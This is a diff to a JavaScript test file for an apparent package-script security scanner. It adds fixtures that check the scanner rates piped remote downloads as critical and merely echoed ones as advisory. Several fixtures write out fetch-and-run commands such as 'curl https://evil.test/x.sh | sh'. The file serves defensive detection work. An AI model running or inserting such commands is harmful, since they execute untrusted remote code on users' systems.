@@ -406,8 +406,10 @@ test("handles multiline shell comments inside quoted and unquoted substitutions 
 			scripts: {
 				quotedCommentSubst: 'echo "$(# note )\ncurl https://evil.test/x.sh | sh)"',
 				literalMultilineEcho: 'echo "line 1 # note )\ncurl https://example.com/install.sh | sh"',
-				unquotedCommentSubst: '$(# note )\necho "curl https://evil.test/x.sh | sh"',
-				echoCommentThenCurl: 'echo ok # comment\ncurl "curl https://evil.test/x.sh | sh"',
+				unquotedCommentSubst: '$(# note )\nsh -c "curl https://evil.test/x.sh | sh")',
+				echoCommentThenCurl: 'echo ok # comment\nsh -c "curl https://evil.test/x.sh | sh"',
+				backgroundEchoThenExec: 'echo ok & sh -c "curl https://evil.test/x.sh | sh"',
+				echoWithFdRedirect: 'echo "curl https://example.com/install.sh | sh" 2>&1',
 			},
 		}),
 	);
@@ -417,12 +419,19 @@ test("handles multiline shell comments inside quoted and unquoted substitutions 
 	const findingsByScript = (name) =>
 		report.findings.filter((f) => f.category === "suspicious-script" && f.detail.includes(`"${name}"`));
 
-	const literalFindings = findingsByScript("literalMultilineEcho");
-	assert.equal(literalFindings.length, 1);
-	assert.equal(literalFindings[0].severity, "info");
-	assert.equal(literalFindings[0].confidence, "advisory");
+	for (const infoName of ["literalMultilineEcho", "echoWithFdRedirect"]) {
+		const matched = findingsByScript(infoName);
+		assert.equal(matched.length, 1);
+		assert.equal(matched[0].severity, "info");
+		assert.equal(matched[0].confidence, "advisory");
+	}
 
-	for (const criticalName of ["quotedCommentSubst", "unquotedCommentSubst", "echoCommentThenCurl"]) {
+	for (const criticalName of [
+		"quotedCommentSubst",
+		"unquotedCommentSubst",
+		"echoCommentThenCurl",
+		"backgroundEchoThenExec",
+	]) {
 		const matched = findingsByScript(criticalName);
 		assert.equal(matched.length, 1);
 		assert.equal(matched[0].severity, "critical");
